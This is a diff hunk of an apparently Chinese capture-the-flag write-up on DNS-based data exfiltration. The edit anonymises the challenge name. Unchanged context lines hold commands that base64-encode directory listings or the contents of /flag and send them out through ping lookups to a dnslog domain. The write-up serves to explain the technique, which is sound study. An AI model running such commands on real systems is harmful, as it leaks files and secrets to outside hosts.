@@ -73,7 +73,7 @@ execSync('ping $(echo $(ls)|base64 -w0)uth1r9.dnslog.cn')
 ping $(echo $(cat /flag)|base64 -w0).<your-dnslog-domain>
 ```
 
-原文在 L3HCTF escape-web 题中使用该方式外带容器目录结构与后续 flag 内容，并称成功外带；图04 的平台回显 ping 错误串即 base64(ls 输出)，图05 解码得目录列表，但原文未贴 dnslog 收包截图，查询是否到达 dnslog 由回显与解码结果间接印证。
+原文在某 CTF 题中使用该方式外带容器目录结构与后续 flag 内容，并称成功外带；图04 的平台回显 ping 错误串即 base64(ls 输出)，图05 解码得目录列表，但原文未贴 dnslog 收包截图，查询是否到达 dnslog 由回显与解码结果间接印证。
 
 ## 变体与关联
 
